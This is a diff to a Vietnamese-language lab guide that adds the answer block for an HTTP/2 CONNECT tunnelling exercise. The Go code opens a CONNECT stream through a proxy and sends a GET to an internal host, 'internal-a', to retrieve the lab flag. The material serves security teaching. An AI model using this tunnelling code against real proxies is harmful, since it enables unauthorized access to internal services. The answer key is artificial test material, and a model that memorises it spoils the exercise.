@@ -74,6 +74,77 @@ Output mong đợi kết thúc bằng:
     <p>FLAG: LAB09{h2_connect_tunnel_reached_internal}</p>
 ```
 
+### Đáp án — block `Tunnel` (CP2)
+
+Nguồn đầy đủ: `attacker/attack_solution.go`. Mở CONNECT, chờ `:status 200`, gửi
+GET dưới dạng **DATA** trên chính stream đó, rồi gom các DATA frame trả về tới khi
+`StreamEnded()`. Trả lời PING trong lúc chờ để kết nối không chết.
+
+```go
+func (c *Conn) Tunnel(authority string) (string, error) {
+	id := c.allocID()
+	if err := c.writeConnect(id, authority); err != nil {
+		return "", err
+	}
+	c.nc.SetReadDeadline(time.Now().Add(readTimeout))
+	// Chờ response của CONNECT.
+	for {
+		f, err := c.fr.ReadFrame()
+		if err != nil {
+			return "", err
+		}
+		if mh, ok := f.(*http2.MetaHeadersFrame); ok && mh.StreamID == id {
+			if mh.PseudoValue("status") != "200" {
+				return "", fmt.Errorf("CONNECT failed: status %s", mh.PseudoValue("status"))
+			}
+			break
+		}
+		if rst, ok := f.(*http2.RSTStreamFrame); ok && rst.StreamID == id {
+			return "", fmt.Errorf("CONNECT reset: %s", rst.ErrCode)
+		}
+	}
+	req := "GET / HTTP/1.1\r\nHost: internal-a\r\nConnection: close\r\n\r\n"
+	if err := c.fr.WriteData(id, false, []byte(req)); err != nil {
+		return "", err
+	}
+	// Đọc response tunnel.
+	var buf bytes.Buffer
+	c.nc.SetReadDeadline(time.Now().Add(readTimeout))
+	for {
+		f, err := c.fr.ReadFrame()
+		if err != nil {
+			break
+		}
+		switch fr := f.(type) {
+		case *http2.DataFrame:
+			if fr.StreamID == id {
+				buf.Write(fr.Data())
+				if fr.StreamEnded() {
+					return buf.String(), nil
+				}
+			}
+		case *http2.RSTStreamFrame:
+			if fr.StreamID == id {
+				if buf.Len() > 0 {
+					return buf.String(), nil
+				}
+				return "", fmt.Errorf("stream reset: %s", fr.ErrCode)
+			}
+		case *http2.PingFrame:
+			if !fr.IsAck() {
+				c.fr.WritePing(true, fr.Data)
+			}
+		}
+	}
+	if buf.Len() == 0 {
+		return "", fmt.Errorf("no response data")
+	}
+	return buf.String(), nil
+}
+```
+
+Nhớ thêm import `bytes` và `time`.
+
 ---
 
 ## 3. Kết quả — hai phép thử chứng minh "lỗi ở proxy"
